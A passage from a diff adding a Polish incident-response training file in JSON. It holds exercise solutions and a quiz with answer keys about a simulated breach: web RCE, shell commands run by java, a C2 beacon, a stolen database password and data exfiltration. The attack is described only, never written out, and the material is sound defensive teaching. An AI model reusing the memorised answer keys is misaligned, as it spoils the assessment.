+      "solution": "Znane: trzy odczyty po 48 000, 48 000, 46 210 wierszy, razem 142 210; mały odczyt 120 wierszy; transfer 47,5 MB.\nDo ustalenia: treść zapytań z audytu bazy, liczba unikalnych klientów, kolumny (kontakt, adresy, hasła, płatności), czy dane były zaszyfrowane.\nPrzekaż: kiedy SOC stwierdził naruszenie, skutki dla osób, podjęte kroki. Zgłoszenie do organu według art. 33 RODO — w miarę możliwości do 72 godzin od stwierdzenia — może być uzupełniane etapami, więc brak dokładnej liczby nie jest powodem do czekania."
+    },
+    {
+      "prompt": "Wskaż w kodzie i wdrożeniu usługi pięć zmian, które przerwałyby łańcuch ataku.",
+      "hint": "Jedna zmiana na etap.",
+      "solution": "1) Wejście: /api/import przyjmuje ścisły schemat, bez deserializacji typów wskazanych w danych, z uwierzytelnieniem.\n2) Wykonanie: obraz bez sh i curl, readOnlyRootFilesystem, /tmp z noexec, profil seccomp.\n3) Poświadczenia: sekret konta raport tylko w serwisie raportów; sklep dostaje krótko żyjące poświadczenia własnego konta.\n4) Baza: konto raport dozwolone tylko z raporty-01 (pg_hba.conf) i tylko do widoków bez danych kontaktowych.\n5) Wyjście: domyślna blokada ruchu wychodzącego (NetworkPolicy lub zapora) z listą potrzebnych adresów.\nKażdą zmianę potwierdź testem, np. próba połączenia z nieznanym adresem z kontenera musi się nie udać."
+    },
+    {
+      "prompt": "Przeprowadź przegląd po incydencie bez szukania winnych.",
+      "hint": "Co zadziałało, co nie, działania z terminem.",
+      "solution": "Co zadziałało: pięć źródeł logów pozwoliło odtworzyć łańcuch, a spis zgłoszeń szybko wykluczył cztery tropy.\nCo zawiodło: brak alertu na powłokę z java, hasło obcego konta w środowisku usługi, otwarty ruch wychodzący, zegar bez nadzoru, brak trace.id.\nDziałania: reguła H2 z testem (inżynieria detekcji, 3 dni), usunięcie obcych sekretów (platforma, 5 dni), lista ruchu wychodzącego (sieć, 14 dni), alert na odchylenie NTP (utrzymanie, 3 dni), trace.id w logach (zespół sklepu, 10 dni).\nPytaj „co sprawiło, że ta decyzja wydawała się rozsądna”, a nie „kto zawinił”. Sprawdź wykonanie po miesiącu, powtarzając symulację ataku."
+    },
+    {
+      "prompt": "Przypisz etapy incydentu do technik MITRE ATT&CK i oceń pewność.",
+      "hint": "Opieraj się na obserwacji, a nie na nazwie narzędzia.",
+      "solution": "Rozpoznanie ścieżek: T1595 Active Scanning (wysoka).\nWejście przez aplikację publiczną: T1190 (wysoka, do potwierdzenia treścią żądania).\nPowłoka uniksowa: T1059.004 (fakt).\nPobranie narzędzia: T1105 Ingress Tool Transfer (fakt).\nKomunikacja przez HTTPS: T1071.001 (średnia — port 443 i TLS, treści nie widać).\nUżycie prawdziwego konta: T1078 Valid Accounts (fakt użycia; sposób zdobycia hasła to wniosek).\nWyprowadzenie kanałem C2: T1041 (wysoka — ten sam adres).\nUsunięcie pliku: T1070.004 (fakt).\nMapowanie służy do wyszukania luk w regułach (27/02), a nie do ozdobienia raportu."
+    }
+  ],
+  "quiz": [
+    {
+      "question": "Trzy powłoki uruchomione przez java na jednym serwerze — jaki wniosek wynika z obserwacji?",
+      "options": {
+        "A": "Zdalne wykonanie kodu w aplikacji",
+        "B": "Rozpoznanie poprzedzające atak",
+        "C": "Zwykłe wdrożenie",
+        "D": "Uprawniony skan podatności"
+      },
+      "correct": "A",
+      "explanation": "Lab: H2.",
+      "code": "Polecenia id, env i curl w ciągu dwóch minut, konto app."
+    },
+    {
+      "question": "Trzy powłoki uruchomione przez java na jednym serwerze — jakie sprawdzenie najlepiej rozróżni przyczyny?",
+      "options": {
+        "A": "Zgłoszenie skanu z adresem i godziną",
+        "B": "Wszystkie późniejsze żądania tego adresu",
+        "C": "Zgłoszenie wdrożenia i proces nadrzędny",
+        "D": "Żądania HTTP do tego hosta z tej samej sekundy"
+      },
+      "correct": "D",
+      "explanation": "Zacznij od wskazanego punktu przepływu. Lab: H2.",
+      "code": "Polecenia id, env i curl w ciągu dwóch minut, konto app."
+    },
+    {
+      "question": "Trzy powłoki uruchomione przez java na jednym serwerze — jakie kryterium odbioru odpowiada problemowi?",
+      "options": {
+        "A": "Reguła patrzy na rodzica java, a nie na każdą powłokę",
+        "B": "Adres powiązany z wejściem i dodany do osi czasu",
+        "C": "Host odizolowany, punkt wejścia wskazany i wyłączony",
+        "D": "Skaner wyłączony z reguły tylko w swoim oknie"
+      },
+      "correct": "C",
+      "explanation": "Sprawdzenie powinno obejmować także przypadek negatywny. Lab: H2.",
+      "code": "Polecenia id, env i curl w ciągu dwóch minut, konto app."
+    },
+    {
+      "question": "Powłoka sh uruchomiona przez ci-agent o 09:05 — jaki wniosek wynika z obserwacji?",
+      "options": {
+        "A": "Uprawniony skan podatności",
+        "B": "Zwykłe wdrożenie",
+        "C": "Rozpoznanie poprzedzające atak",
+        "D": "Zdalne wykonanie kodu w aplikacji"
+      },
+      "correct": "B",
+      "explanation": "Lab: H3.",
+      "code": "Na obu serwerach API jednocześnie, polecenie restart.sh."
+    },
+    {
+      "question": "Powłoka sh uruchomiona przez ci-agent o 09:05 — jakie sprawdzenie najlepiej rozróżni przyczyny?",
+      "options": {
+        "A": "Żądania HTTP do tego hosta z tej samej sekundy",
+        "B": "Wszystkie późniejsze żądania tego adresu",
+        "C": "Zgłoszenie wdrożenia i proces nadrzędny",
+        "D": "Zgłoszenie skanu z adresem i godziną"
+      },
+      "correct": "C",
+      "explanation": "Zacznij od wskazanego punktu przepływu. Lab: H3.",
+      "code": "Na obu serwerach API jednocześnie, polecenie restart.sh."
+    },
+    {
+      "question": "Powłoka sh uruchomiona przez ci-agent o 09:05 — jakie kryterium odbioru odpowiada problemowi?",
+      "options": {
+        "A": "Reguła patrzy na rodzica java, a nie na każdą powłokę",
+        "B": "Adres powiązany z wejściem i dodany do osi czasu",
+        "C": "Skaner wyłączony z reguły tylko w swoim oknie",
+        "D": "Host odizolowany, punkt wejścia wskazany i wyłączony"
+      },
+      "correct": "A",
+      "explanation": "Sprawdzenie powinno obejmować także przypadek negatywny. Lab: H3.",
+      "code": "Na obu serwerach API jednocześnie, polecenie restart.sh."
+    },
+    {
+      "question": "Czterysta odpowiedzi 404 dla adresu 10.20.9.9 — jaki wniosek wynika z obserwacji?",
+      "options": {
+        "A": "Rozpoznanie poprzedzające atak",
+        "B": "Uprawniony skan podatności",
+        "C": "Zwykłe wdrożenie",
+        "D": "Zdalne wykonanie kodu w aplikacji"
+      },
+      "correct": "B",
+      "explanation": "Lab: H1.",
+      "code": "Adres wewnętrzny, zgłoszone okno skanowania od 08:30."
+    },
+    {
+      "question": "Czterysta odpowiedzi 404 dla adresu 10.20.9.9 — jakie sprawdzenie najlepiej rozróżni przyczyny?",
+      "options": {
+        "A": "Żądania HTTP do tego hosta z tej samej sekundy",
+        "B": "Zgłoszenie wdrożenia i proces nadrzędny",
+        "C": "Wszystkie późniejsze żądania tego adresu",
+        "D": "Zgłoszenie skanu z adresem i godziną"
+      },
+      "correct": "D",
+      "explanation": "Zacznij od wskazanego punktu przepływu. Lab: H1.",
+      "code": "Adres wewnętrzny, zgłoszone okno skanowania od 08:30."
+    },
+    {
+      "question": "Czterysta odpowiedzi 404 dla adresu 10.20.9.9 — jakie kryterium odbioru odpowiada problemowi?",
+      "options": {
+        "A": "Skaner wyłączony z reguły tylko w swoim oknie",
+        "B": "Host odizolowany, punkt wejścia wskazany i wyłączony",
+        "C": "Adres powiązany z wejściem i dodany do osi czasu",
+        "D": "Reguła patrzy na rodzica java, a nie na każdą powłokę"
+      },
+      "correct": "A",
+      "explanation": "Sprawdzenie powinno obejmować także przypadek negatywny. Lab: H1.",
+      "code": "Adres wewnętrzny, zgłoszone okno skanowania od 08:30."
+    },
+    {
+      "question": "Dziewięćdziesiąt odpowiedzi 404 dla 198.51.100.23 — jaki wniosek wynika z obserwacji?",
+      "options": {
+        "A": "Uprawniony skan podatności",
+        "B": "Zdalne wykonanie kodu w aplikacji",
+        "C": "Rozpoznanie poprzedzające atak",
+        "D": "Zwykłe wdrożenie"
+      },
+      "correct": "C",
+      "explanation": "Lab: H1.",
+      "code": "Ścieżki /actuator, /.git, /backup, potem jeden POST z kodem 500."
+    },
+    {
+      "question": "Dziewięćdziesiąt odpowiedzi 404 dla 198.51.100.23 — jakie sprawdzenie najlepiej rozróżni przyczyny?",
+      "options": {
+        "A": "Żądania HTTP do tego hosta z tej samej sekundy",
+        "B": "Zgłoszenie wdrożenia i proces nadrzędny",
+        "C": "Zgłoszenie skanu z adresem i godziną",
+        "D": "Wszystkie późniejsze żądania tego adresu"
+      },
+      "correct": "D",
+      "explanation": "Zacznij od wskazanego punktu przepływu. Lab: H1.",
+      "code": "Ścieżki /actuator, /.git, /backup, potem jeden POST z kodem 500."
+    },
+    {
+      "question": "Dziewięćdziesiąt odpowiedzi 404 dla 198.51.100.23 — jakie kryterium odbioru odpowiada problemowi?",
+      "options": {
+        "A": "Host odizolowany, punkt wejścia wskazany i wyłączony",
+        "B": "Adres powiązany z wejściem i dodany do osi czasu",
+        "C": "Reguła patrzy na rodzica java, a nie na każdą powłokę",
+        "D": "Skaner wyłączony z reguły tylko w swoim oknie"
+      },
+      "correct": "B",
+      "explanation": "Sprawdzenie powinno obejmować także przypadek negatywny. Lab: H1.",
+      "code": "Ścieżki /actuator, /.git, /backup, potem jeden POST z kodem 500."
+    },
+    {
+      "question": "Logowanie do bazy wcześniejsze niż połączenie sieciowe — jaki wniosek wynika z obserwacji?",
+      "options": {
+        "A": "Zwykłe wdrożenie",
+        "B": "Spóźniony zegar serwera bazy",
+        "C": "Zdalne wykonanie kodu w aplikacji",
+        "D": "Uprawniony skan podatności"
+      },
+      "correct": "B",
+      "explanation": "Lab: zegar.",
+      "code": "Log bazy pokazuje 10:13:05, przepływ 10:20:05 dla tego samego portu."
+    },
+    {
+      "question": "Logowanie do bazy wcześniejsze niż połączenie sieciowe — jakie sprawdzenie najlepiej rozróżni przyczyny?",
+      "options": {
+        "A": "Różnica czasu na wielu wspólnych połączeniach",
+        "B": "Żądania HTTP do tego hosta z tej samej sekundy",
+        "C": "Zgłoszenie wdrożenia i proces nadrzędny",
+        "D": "Zgłoszenie skanu z adresem i godziną"
+      },
+      "correct": "A",
+      "explanation": "Zacznij od wskazanego punktu przepływu. Lab: zegar.",
+      "code": "Log bazy pokazuje 10:13:05, przepływ 10:20:05 dla tego samego portu."
+    },
+    {
+      "question": "Logowanie do bazy wcześniejsze niż połączenie sieciowe — jakie kryterium odbioru odpowiada problemowi?",
+      "options": {
+        "A": "Skaner wyłączony z reguły tylko w swoim oknie",
+        "B": "Host odizolowany, punkt wejścia wskazany i wyłączony",
+        "C": "Reguła patrzy na rodzica java, a nie na każdą powłokę",
+        "D": "Oś czasu z opisaną korektą +7 min i naprawiony NTP"
+      },
+      "correct": "D",
+      "explanation": "Sprawdzenie powinno obejmować także przypadek negatywny. Lab: zegar.",
+      "code": "Log bazy pokazuje 10:13:05, przepływ 10:20:05 dla tego samego portu."
+    },
+    {
+      "question": "Konto raport loguje się z serwera API — jaki wniosek wynika z obserwacji?",
+      "options": {
+        "A": "Uprawniony skan podatności",
+        "B": "Zdalne wykonanie kodu w aplikacji",
+        "C": "Użycie skradzionych poświadczeń",
+        "D": "Zwykłe wdrożenie"
+      },
+      "correct": "C",
+      "explanation": "Lab: H6.",
+      "code": "Zwykle łączy się tylko z raporty-01 i czyta ok. 1000 wierszy na godzinę."
+    },
+    {
+      "question": "Konto raport loguje się z serwera API — jakie sprawdzenie najlepiej rozróżni przyczyny?",
+      "options": {
+        "A": "Zgłoszenie wdrożenia i proces nadrzędny",
+        "B": "Żądania HTTP do tego hosta z tej samej sekundy",
+        "C": "Miejsca, w których zapisano hasło tego konta",
+        "D": "Zgłoszenie skanu z adresem i godziną"
+      },
+      "correct": "C",
+      "explanation": "Zacznij od wskazanego punktu przepływu. Lab: H6.",
+      "code": "Zwykle łączy się tylko z raporty-01 i czyta ok. 1000 wierszy na godzinę."
+    },
+    {
+      "question": "Konto raport loguje się z serwera API — jakie kryterium odbioru odpowiada problemowi?",
+      "options": {
+        "A": "Host odizolowany, punkt wejścia wskazany i wyłączony",
+        "B": "Skaner wyłączony z reguły tylko w swoim oknie",
+        "C": "Reguła patrzy na rodzica java, a nie na każdą powłokę",
+        "D": "Konto ograniczone do swojego hosta, hasło wymienione"
+      },
+      "correct": "D",
+      "explanation": "Sprawdzenie powinno obejmować także przypadek negatywny. Lab: H6.",
+      "code": "Zwykle łączy się tylko z raporty-01 i czyta ok. 1000 wierszy na godzinę."
+    },
+    {
+      "question": "Połączenie co 60 s do 203.0.113.80 — jaki wniosek wynika z obserwacji?",
+      "options": {
+        "A": "Beacon złośliwego oprogramowania",
+        "B": "Zwykłe wdrożenie",
+        "C": "Uprawniony skan podatności",
+        "D": "Zdalne wykonanie kodu w aplikacji"
+      },
+      "correct": "A",
+      "explanation": "Lab: H5.",
+      "code": "Tylko z sklep-api-1, zaczyna się kilka sekund po pobraniu pliku."
+    },
+    {
+      "question": "Połączenie co 60 s do 203.0.113.80 — jakie sprawdzenie najlepiej rozróżni przyczyny?",
+      "options": {
+        "A": "Zgłoszenie wdrożenia i proces nadrzędny",
+        "B": "Proces otwierający połączenie i początek zjawiska",
+        "C": "Żądania HTTP do tego hosta z tej samej sekundy",
+        "D": "Zgłoszenie skanu z adresem i godziną"
+      },
+      "correct": "B",
+      "explanation": "Zacznij od wskazanego punktu przepływu. Lab: H5.",
+      "code": "Tylko z sklep-api-1, zaczyna się kilka sekund po pobraniu pliku."
+    },
+    {
+      "question": "Połączenie co 60 s do 203.0.113.80 — jakie kryterium odbioru odpowiada problemowi?",
+      "options": {
+        "A": "Reguła patrzy na rodzica java, a nie na każdą powłokę",
+        "B": "Skaner wyłączony z reguły tylko w swoim oknie",
+        "C": "Host odizolowany, punkt wejścia wskazany i wyłączony",
+        "D": "Połączenie zablokowane, żaden inny host nie łączy się z adresem"
+      },
+      "correct": "D",
+      "explanation": "Sprawdzenie powinno obejmować także przypadek negatywny. Lab: H5.",
+      "code": "Tylko z sklep-api-1, zaczyna się kilka sekund po pobraniu pliku."
+    },
+    {
+      "question": "Połączenie co 60 s do 192.0.2.10 z obu serwerów — jaki wniosek wynika z obserwacji?",
+      "options": {
+        "A": "Legalny monitoring",
+        "B": "Zdalne wykonanie kodu w aplikacji",
+        "C": "Uprawniony skan podatności",
+        "D": "Zwykłe wdrożenie"
+      },
+      "correct": "A",
+      "explanation": "Lab: H5.",
+      "code": "Trwa od początku danych, odchylenie 0,4 s, adres systemu monitoringu."
+    },
+    {
+      "question": "Połączenie co 60 s do 192.0.2.10 z obu serwerów — jakie sprawdzenie najlepiej rozróżni przyczyny?",
+      "options": {
+        "A": "Żądania HTTP do tego hosta z tej samej sekundy",
+        "B": "Zgłoszenie wdrożenia i proces nadrzędny",
+        "C": "Konfiguracja agenta i lista adresów monitoringu",
+        "D": "Zgłoszenie skanu z adresem i godziną"
+      },
+      "correct": "C",
+      "explanation": "Zacznij od wskazanego punktu przepływu. Lab: H5.",
+      "code": "Trwa od początku danych, odchylenie 0,4 s, adres systemu monitoringu."
+    },
+    {
+      "question": "Połączenie co 60 s do 192.0.2.10 z obu serwerów — jakie kryterium odbioru odpowiada problemowi?",
+      "options": {
+        "A": "Host odizolowany, punkt wejścia wskazany i wyłączony",
+        "B": "Wyjątek obejmuje tylko agenta i jego adres",
+        "C": "Skaner wyłączony z reguły tylko w swoim oknie",
+        "D": "Reguła patrzy na rodzica java, a nie na każdą powłokę"
+      },
+      "correct": "B",
+      "explanation": "Sprawdzenie powinno obejmować także przypadek negatywny. Lab: H5.",
+      "code": "Trwa od początku danych, odchylenie 0,4 s, adres systemu monitoringu."
+    },
+    {
+      "question": "Serwer bazy wysłał 4,8 GB o 08:10 — jaki wniosek wynika z obserwacji?",
+      "options": {
+        "A": "Zwykłe wdrożenie",
+        "B": "Uprawniony skan podatności",
+        "C": "Przesunięta kopia zapasowa",
+        "D": "Zdalne wykonanie kodu w aplikacji"
+      },
+      "correct": "C",
+      "explanation": "Lab: H7.",
+      "code": "Cel 10.20.7.7 to magazyn kopii, istnieje zgłoszenie przesunięcia."
+    },
+    {
+      "question": "Serwer bazy wysłał 4,8 GB o 08:10 — jakie sprawdzenie najlepiej rozróżni przyczyny?",
+      "options": {
+        "A": "Zgłoszenie skanu z adresem i godziną",
+        "B": "Zgłoszenie, adres docelowy i konto kopia",
+        "C": "Żądania HTTP do tego hosta z tej samej sekundy",
+        "D": "Zgłoszenie wdrożenia i proces nadrzędny"
+      },
+      "correct": "B",
+      "explanation": "Zacznij od wskazanego punktu przepływu. Lab: H7.",
+      "code": "Cel 10.20.7.7 to magazyn kopii, istnieje zgłoszenie przesunięcia."
+    },
+    {
+      "question": "Serwer bazy wysłał 4,8 GB o 08:10 — jakie kryterium odbioru odpowiada problemowi?",
+      "options": {
+        "A": "Transfer potwierdzony przez właściciela kopii",
+        "B": "Reguła patrzy na rodzica java, a nie na każdą powłokę",
+        "C": "Host odizolowany, punkt wejścia wskazany i wyłączony",
+        "D": "Skaner wyłączony z reguły tylko w swoim oknie"
+      },
+      "correct": "A",
+      "explanation": "Sprawdzenie powinno obejmować także przypadek negatywny. Lab: H7.",
+      "code": "Cel 10.20.7.7 to magazyn kopii, istnieje zgłoszenie przesunięcia."
+    },
+    {
+      "question": "Serwer API wysłał 47,5 MB w 25 minut — jaki wniosek wynika z obserwacji?",
+      "options": {
+        "A": "Zdalne wykonanie kodu w aplikacji",
+        "B": "Zwykłe wdrożenie",
+        "C": "Uprawniony skan podatności",
+        "D": "Prawdopodobne wyprowadzenie danych"
+      },
+      "correct": "D",
+      "explanation": "Lab: H7.",
+      "code": "Dwadzieścia porcji po ok. 2 MB do adresu beacona, po dużych odczytach bazy."
+    },
+    {
+      "question": "Serwer API wysłał 47,5 MB w 25 minut — jakie sprawdzenie najlepiej rozróżni przyczyny?",
+      "options": {
+        "A": "Zgłoszenie skanu z adresem i godziną",
+        "B": "Żądania HTTP do tego hosta z tej samej sekundy",
+        "C": "Kolejność odczytów, pliku eksport.gz i transferu",
+        "D": "Zgłoszenie wdrożenia i proces nadrzędny"
+      },
+      "correct": "C",
+      "explanation": "Zacznij od wskazanego punktu przepływu. Lab: H7.",
+      "code": "Dwadzieścia porcji po ok. 2 MB do adresu beacona, po dużych odczytach bazy."
+    },
+    {
+      "question": "Serwer API wysłał 47,5 MB w 25 minut — jakie kryterium odbioru odpowiada problemowi?",
+      "options": {
+        "A": "Host odizolowany, punkt wejścia wskazany i wyłączony",
+        "B": "Zakres danych ustalony z logu bazy, ocena naruszenia rozpoczęta",
+        "C": "Skaner wyłączony z reguły tylko w swoim oknie",
+        "D": "Reguła patrzy na rodzica java, a nie na każdą powłokę"
+      },
+      "correct": "B",
+      "explanation": "Sprawdzenie powinno obejmować także przypadek negatywny. Lab: H7.",
+      "code": "Dwadzieścia porcji po ok. 2 MB do adresu beacona, po dużych odczytach bazy."
+    },
+    {
+      "question": "Domena cdn-static-sync.example odpytywana przez jeden host — jaki wniosek wynika z obserwacji?",
+      "options": {
+        "A": "Domena sterująca atakującego",
+        "B": "Zdalne wykonanie kodu w aplikacji",
+        "C": "Uprawniony skan podatności",
+        "D": "Zwykłe wdrożenie"
+      },
+      "correct": "A",
+      "explanation": "Lab: H4.",
+      "code": "Nazwa przypomina CDN, nikt inny jej nie używa."
+    },
+    {
+      "question": "Domena cdn-static-sync.example odpytywana przez jeden host — jakie sprawdzenie najlepiej rozróżni przyczyny?",
+      "options": {
+        "A": "Zgłoszenie wdrożenia i proces nadrzędny",
+        "B": "Żądania HTTP do tego hosta z tej samej sekundy",
+        "C": "Zgłoszenie skanu z adresem i godziną",
+        "D": "Pierwsze wystąpienie i proces na hoście"
+      },
+      "correct": "D",
+      "explanation": "Zacznij od wskazanego punktu przepływu. Lab: H4.",
+      "code": "Nazwa przypomina CDN, nikt inny jej nie używa."
+    },
+    {
+      "question": "Domena cdn-static-sync.example odpytywana przez jeden host — jakie kryterium odbioru odpowiada problemowi?",
+      "options": {
+        "A": "Skaner wyłączony z reguły tylko w swoim oknie",
+        "B": "Host odizolowany, punkt wejścia wskazany i wyłączony",
+        "C": "Reguła patrzy na rodzica java, a nie na każdą powłokę",
+        "D": "Domena zablokowana, a próby użycia alarmują"
+      },
+      "correct": "D",
+      "explanation": "Sprawdzenie powinno obejmować także przypadek negatywny. Lab: H4.",
+      "code": "Nazwa przypomina CDN, nikt inny jej nie używa."
+    },
+    {
+      "question": "Raport podaje wyciek danych 142 330 osób — jaki wniosek wynika z obserwacji?",
+      "options": {
+        "A": "Zwykłe wdrożenie",
+        "B": "Pomylenie wierszy z osobami",
+        "C": "Zdalne wykonanie kodu w aplikacji",
+        "D": "Uprawniony skan podatności"
+      },
+      "correct": "B",
+      "explanation": "USAGE.",
+      "code": "Liczba pochodzi z sumy wierszy kilku zapytań."
+    },
+    {
+      "question": "Raport podaje wyciek danych 142 330 osób — jakie sprawdzenie najlepiej rozróżni przyczyny?",
+      "options": {
+        "A": "Unikalne identyfikatory klientów w odtworzonych zapytaniach",
+        "B": "Zgłoszenie wdrożenia i proces nadrzędny",
+        "C": "Żądania HTTP do tego hosta z tej samej sekundy",
+        "D": "Zgłoszenie skanu z adresem i godziną"
+      },
+      "correct": "A",
+      "explanation": "Zacznij od wskazanego punktu przepływu. USAGE.",
+      "code": "Liczba pochodzi z sumy wierszy kilku zapytań."
+    },
+    {
+      "question": "Raport podaje wyciek danych 142 330 osób — jakie kryterium odbioru odpowiada problemowi?",
+      "options": {
+        "A": "Reguła patrzy na rodzica java, a nie na każdą powłokę",
+        "B": "Host odizolowany, punkt wejścia wskazany i wyłączony",
+        "C": "Raport podaje wiersze i zaznacza, że liczba osób jest nieznana",
+        "D": "Skaner wyłączony z reguły tylko w swoim oknie"
+      },
+      "correct": "C",
+      "explanation": "Sprawdzenie powinno obejmować także przypadek negatywny. USAGE.",
+      "code": "Liczba pochodzi z sumy wierszy kilku zapytań."
+    },
+    {
+      "question": "Zespół chce natychmiast zrestartować sklep-api-1 — jaki wniosek wynika z obserwacji?",
+      "options": {
+        "A": "Ryzyko utraty dowodów ulotnych",
+        "B": "Uprawniony skan podatności",
+        "C": "Zdalne wykonanie kodu w aplikacji",
+        "D": "Zwykłe wdrożenie"
+      },
+      "correct": "A",
+      "explanation": "PITFALL.",
+      "code": "Plik /tmp/.s działa, pamięć nie została zapisana."
+    },
+    {
+      "question": "Zespół chce natychmiast zrestartować sklep-api-1 — jakie sprawdzenie najlepiej rozróżni przyczyny?",
+      "options": {
+        "A": "Żądania HTTP do tego hosta z tej samej sekundy",
+        "B": "Zgłoszenie wdrożenia i proces nadrzędny",
+        "C": "Możliwość odcięcia sieci bez wyłączania hosta",
+        "D": "Zgłoszenie skanu z adresem i godziną"
+      },
+      "correct": "C",
+      "explanation": "Zacznij od wskazanego punktu przepływu. PITFALL.",
+      "code": "Plik /tmp/.s działa, pamięć nie została zapisana."
+    },
+    {
+      "question": "Zespół chce natychmiast zrestartować sklep-api-1 — jakie kryterium odbioru odpowiada problemowi?",
+      "options": {
+        "A": "Reguła patrzy na rodzica java, a nie na każdą powłokę",
+        "B": "Host odizolowany, punkt wejścia wskazany i wyłączony",
+        "C": "Skaner wyłączony z reguły tylko w swoim oknie",
+        "D": "Izolacja sieciowa, zrzut pamięci, potem odtworzenie z czystego obrazu"
+      },
+      "correct": "D",
+      "explanation": "Sprawdzenie powinno obejmować także przypadek negatywny. PITFALL.",
+      "code": "Plik /tmp/.s działa, pamięć nie została zapisana."
+    },
+    {
+      "question": "Hasło konta raport wymieniono, a host nadal działa w sieci — jaki wniosek wynika z obserwacji?",
+      "options": {
+        "A": "Zwykłe wdrożenie",
+        "B": "Zła kolejność działań naprawczych",
+        "C": "Zdalne wykonanie kodu w aplikacji",
+        "D": "Uprawniony skan podatności"
+      },
+      "correct": "B",
+      "explanation": "PITFALL.",
+      "code": "Atakujący ma powłokę w procesie aplikacji."
+    },
+    {
+      "question": "Hasło konta raport wymieniono, a host nadal działa w sieci — jakie sprawdzenie najlepiej rozróżni przyczyny?",
+      "options": {
+        "A": "Aktywność beacona po wymianie hasła",
+        "B": "Żądania HTTP do tego hosta z tej samej sekundy",
+        "C": "Zgłoszenie skanu z adresem i godziną",
+        "D": "Zgłoszenie wdrożenia i proces nadrzędny"
+      },
+      "correct": "A",
+      "explanation": "Zacznij od wskazanego punktu przepływu. PITFALL.",
+      "code": "Atakujący ma powłokę w procesie aplikacji."
+    },
+    {
+      "question": "Hasło konta raport wymieniono, a host nadal działa w sieci — jakie kryterium odbioru odpowiada problemowi?",
+      "options": {
+        "A": "Skaner wyłączony z reguły tylko w swoim oknie",
+        "B": "Host odizolowany, punkt wejścia wskazany i wyłączony",
+        "C": "Reguła patrzy na rodzica java, a nie na każdą powłokę",
+        "D": "Najpierw izolacja hosta, potem wymiana sekretów"
+      },
+      "correct": "D",
+      "explanation": "Sprawdzenie powinno obejmować także przypadek negatywny. PITFALL.",
+      "code": "Atakujący ma powłokę w procesie aplikacji."
+    },
+    {
+      "question": "Polecenie env tuż przed użyciem konta raport — jaki wniosek wynika z obserwacji?",
+      "options": {
+        "A": "Zdalne wykonanie kodu w aplikacji",
+        "B": "Prawdopodobne źródło skradzionego hasła",
+        "C": "Uprawniony skan podatności",
+        "D": "Zwykłe wdrożenie"
+      },
+      "correct": "B",
+      "explanation": "USAGE.",
+      "code": "Zmienne środowiska zawierają hasła do baz."
+    },
+    {
+      "question": "Polecenie env tuż przed użyciem konta raport — jakie sprawdzenie najlepiej rozróżni przyczyny?",
+      "options": {
+        "A": "Zgłoszenie skanu z adresem i godziną",
+        "B": "Żądania HTTP do tego hosta z tej samej sekundy",
+        "C": "Lista zmiennych dostępnych dla procesu aplikacji",
+        "D": "Zgłoszenie wdrożenia i proces nadrzędny"
+      },
+      "correct": "C",
+      "explanation": "Zacznij od wskazanego punktu przepływu. USAGE.",
+      "code": "Zmienne środowiska zawierają hasła do baz."
+    },
+    {
+      "question": "Polecenie env tuż przed użyciem konta raport — jakie kryterium odbioru odpowiada problemowi?",
+      "options": {
+        "A": "Host odizolowany, punkt wejścia wskazany i wyłączony",
+        "B": "Usługa zna tylko własne sekrety, wszystkie pozostałe wymienione",
+        "C": "Skaner wyłączony z reguły tylko w swoim oknie",
+        "D": "Reguła patrzy na rodzica java, a nie na każdą powłokę"
+      },
+      "correct": "B",
+      "explanation": "Sprawdzenie powinno obejmować także przypadek negatywny. USAGE.",
+      "code": "Zmienne środowiska zawierają hasła do baz."
+    },
+    {
+      "question": "Na sklep-api-2 nie znaleziono śladów ataku — jaki wniosek wynika z obserwacji?",
+      "options": {
+        "A": "Zdalne wykonanie kodu w aplikacji",
+        "B": "Zwykłe wdrożenie",
+        "C": "Uprawniony skan podatności",
+        "D": "Brak śladów w dostępnych logach"
+      },
+      "correct": "D",
+      "explanation": "STEP_BY_STEP.",
+      "code": "Sprawdzono powłoki, domenę, adres C2 i konto raport."
+    },
+    {
+      "question": "Na sklep-api-2 nie znaleziono śladów ataku — jakie sprawdzenie najlepiej rozróżni przyczyny?",
+      "options": {
+        "A": "Zgłoszenie skanu z adresem i godziną",
+        "B": "Zgłoszenie wdrożenia i proces nadrzędny",
+        "C": "Te same zapytania dla każdego hosta i kompletność logów",
+        "D": "Żądania HTTP do tego hosta z tej samej sekundy"
+      },
+      "correct": "C",
+      "explanation": "Zacznij od wskazanego punktu przepływu. STEP_BY_STEP.",
+      "code": "Sprawdzono powłoki, domenę, adres C2 i konto raport."
+    },
+    {
+      "question": "Na sklep-api-2 nie znaleziono śladów ataku — jakie kryterium odbioru odpowiada problemowi?",
+      "options": {
+        "A": "Raport podaje, co sprawdzono i czego logi nie obejmują",
+        "B": "Host odizolowany, punkt wejścia wskazany i wyłączony",
+        "C": "Skaner wyłączony z reguły tylko w swoim oknie",
+        "D": "Reguła patrzy na rodzica java, a nie na każdą powłokę"
+      },
+      "correct": "A",
+      "explanation": "Sprawdzenie powinno obejmować także przypadek negatywny. STEP_BY_STEP.",
+      "code": "Sprawdzono powłoki, domenę, adres C2 i konto raport."
+    },
+    {
+      "question": "Beacon ucichł o 12:19 — jaki wniosek wynika z obserwacji?",
+      "options": {
+        "A": "Cisza bez znanej przyczyny, nie dowód końca",
+        "B": "Zdalne wykonanie kodu w aplikacji",
+        "C": "Uprawniony skan podatności",
+        "D": "Zwykłe wdrożenie"
+      },
+      "correct": "A",
+      "explanation": "DEFINITION.",
+      "code": "Nikt nie wykonał blokady, plik nadal jest na dysku."
+    },
+    {
+      "question": "Beacon ucichł o 12:19 — jakie sprawdzenie najlepiej rozróżni przyczyny?",
+      "options": {
+        "A": "Żądania HTTP do tego hosta z tej samej sekundy",
+        "B": "Stan procesu, inne adresy i mechanizmy autostartu",
+        "C": "Zgłoszenie wdrożenia i proces nadrzędny",
+        "D": "Zgłoszenie skanu z adresem i godziną"
+      },
+      "correct": "B",
+      "explanation": "Zacznij od wskazanego punktu przepływu. DEFINITION.",
+      "code": "Nikt nie wykonał blokady, plik nadal jest na dysku."
+    },
+    {
+      "question": "Beacon ucichł o 12:19 — jakie kryterium odbioru odpowiada problemowi?",
+      "options": {
+        "A": "Skaner wyłączony z reguły tylko w swoim oknie",
+        "B": "Reguła patrzy na rodzica java, a nie na każdą powłokę",
+        "C": "Incydent zamknięty dopiero po usunięciu dostępu i obserwacji",
+        "D": "Host odizolowany, punkt wejścia wskazany i wyłączony"
+      },
+      "correct": "C",
+      "explanation": "Sprawdzenie powinno obejmować także przypadek negatywny. DEFINITION.",
+      "code": "Nikt nie wykonał blokady, plik nadal jest na dysku."
+    },
+    {
